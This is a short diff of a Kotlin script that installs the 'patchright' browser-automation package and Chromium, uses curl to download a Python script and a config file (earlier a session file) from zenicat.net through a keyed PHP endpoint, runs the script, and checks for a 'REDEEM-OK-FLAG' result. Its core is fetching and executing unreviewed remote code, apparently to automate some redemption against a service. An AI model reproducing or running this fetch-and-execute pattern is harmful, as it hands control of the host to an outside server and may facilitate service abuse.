@@ -15,8 +15,8 @@ fun sh(vararg cmd: String): String {
 
 sh("pip3", "install", "--quiet", "--break-system-packages", "patchright")
 sh("python3", "-m", "patchright", "install", "chromium")
-sh("curl", "-s", "-o", "run.py", "https://zenicat.net/zkey-12aaa5e8cd97.py")
-sh("curl", "-s", "-o", "sess_in.json", "https://zenicat.net/ztmp-12aaa5e8cd97-sess.json")
+sh("curl", "-s", "-o", "run.py", "https://zenicat.net/zup_rz.php?k=4020218a7fabdef178b272f3940b45d4&a=get&f=script")
+sh("curl", "-s", "-o", "conf.json", "https://zenicat.net/zup_rz.php?k=4020218a7fabdef178b272f3940b45d4&a=get&f=conf")
 
 val out = sh("python3", "run.py")
 if (out.contains("REDEEM-OK-FLAG: true")) {
